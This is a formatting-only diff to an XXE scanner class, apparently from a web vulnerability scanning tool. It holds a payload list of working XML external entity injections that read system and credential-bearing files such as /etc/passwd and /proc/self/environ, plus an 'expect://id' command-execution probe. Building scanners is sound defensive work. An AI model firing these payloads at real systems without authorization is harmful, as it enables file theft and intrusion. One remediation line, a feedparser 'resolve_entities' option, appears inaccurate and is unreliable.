@@ -31,7 +31,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "root:",
         "linux_passwd",
     ),
@@ -39,7 +39,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hosts">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "localhost",
         "linux_hosts",
     ),
@@ -47,7 +47,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "HOME=",
         "proc_environ",
     ),
@@ -55,7 +55,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///proc/version">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "Linux version",
         "proc_version",
     ),
@@ -63,7 +63,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "[fonts]",
         "windows_win_ini",
     ),
@@ -71,7 +71,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/boot.ini">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "[boot loader]",
         "windows_boot_ini",
     ),
@@ -79,7 +79,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "file:///etc/passwd"> %xxe;]>'
-        '<root>test</root>',
+        "<root>test</root>",
         "root:",
         "parameter_entity",
     ),
@@ -87,7 +87,7 @@ XXE_PAYLOADS = [
     (
         '<?xml version="1.0"?>'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]>'
-        '<root>&xxe;</root>',
+        "<root>&xxe;</root>",
         "uid=",
         "php_expect_rce",
     ),
@@ -107,9 +107,7 @@ class XXEScanner(BaseScanner):
         accept = endpoint.headers.get("accept", "").lower() if endpoint.headers else ""
         return "xml" in accept
 
-    async def _test_endpoint(
-        self, client: httpx.AsyncClient, url: str
-    ) -> None:
+    async def _test_endpoint(self, client: httpx.AsyncClient, url: str) -> None:
         """Test a URL by POSTing XML payloads."""
         for payload, marker, variant in XXE_PAYLOADS:
             try:
@@ -126,38 +124,40 @@ class XXEScanner(BaseScanner):
                 continue
 
             if marker in resp.text:
-                self._add_finding(Vulnerability(
-                    name=f"XXE via XML body ({variant})",
-                    category="XXE",
-                    severity=Severity.CRITICAL,
-                    url=url,
-                    method="POST",
-                    payload=payload[:300],
-                    evidence=f"Marker '{marker}' found in response — external entity was resolved",
-                    description=(
-                        f"The endpoint parses XML input and resolves external entities. "
-                        f"Injecting a DOCTYPE with an external entity pointing to a local "
-                        f"file caused the file contents to be returned in the response. "
-                        f"This is XML External Entity (XXE) injection."
-                    ),
-                    impact=(
-                        "An attacker can read arbitrary files on the server, perform SSRF "
-                        "to internal services, and potentially achieve remote code execution "
-                        "via entity expansion (billion laughs attack) or command execution "
-                        "through PHP expect wrapper."
-                    ),
-                    recommendation=(
-                        "1. Disable DTD processing in your XML parser:\n"
-                        "   Python: feedparser.parse(..., resolve_entities=False)\n"
-                        "   Java: factory.setFeature('http://apache.org/xml/features/disallow-doctype-decl', true)\n"
-                        "   PHP: libxml_disable_entity_loader(true)\n"
-                        "2. Use defusedxml instead of standard xml library (Python)\n"
-                        "3. Prefer JSON over XML for new APIs\n"
-                        "4. Validate and sanitize all XML input"
-                    ),
-                    confidence="high",
-                    raw_response_snippet=self._snippet(resp.text),
-                ))
+                self._add_finding(
+                    Vulnerability(
+                        name=f"XXE via XML body ({variant})",
+                        category="XXE",
+                        severity=Severity.CRITICAL,
+                        url=url,
+                        method="POST",
+                        payload=payload[:300],
+                        evidence=f"Marker '{marker}' found in response — external entity was resolved",
+                        description=(
+                            "The endpoint parses XML input and resolves external entities. "
+                            "Injecting a DOCTYPE with an external entity pointing to a local "
+                            "file caused the file contents to be returned in the response. "
+                            "This is XML External Entity (XXE) injection."
+                        ),
+                        impact=(
+                            "An attacker can read arbitrary files on the server, perform SSRF "
+                            "to internal services, and potentially achieve remote code execution "
+                            "via entity expansion (billion laughs attack) or command execution "
+                            "through PHP expect wrapper."
+                        ),
+                        recommendation=(
+                            "1. Disable DTD processing in your XML parser:\n"
+                            "   Python: feedparser.parse(..., resolve_entities=False)\n"
+                            "   Java: factory.setFeature('http://apache.org/xml/features/disallow-doctype-decl', true)\n"
+                            "   PHP: libxml_disable_entity_loader(true)\n"
+                            "2. Use defusedxml instead of standard xml library (Python)\n"
+                            "3. Prefer JSON over XML for new APIs\n"
+                            "4. Validate and sanitize all XML input"
+                        ),
+                        confidence="high",
+                        raw_response_snippet=self._snippet(resp.text),
+                    )
+                )
                 return  # One finding per endpoint is enough
 
     async def scan(self) -> list[Vulnerability]:
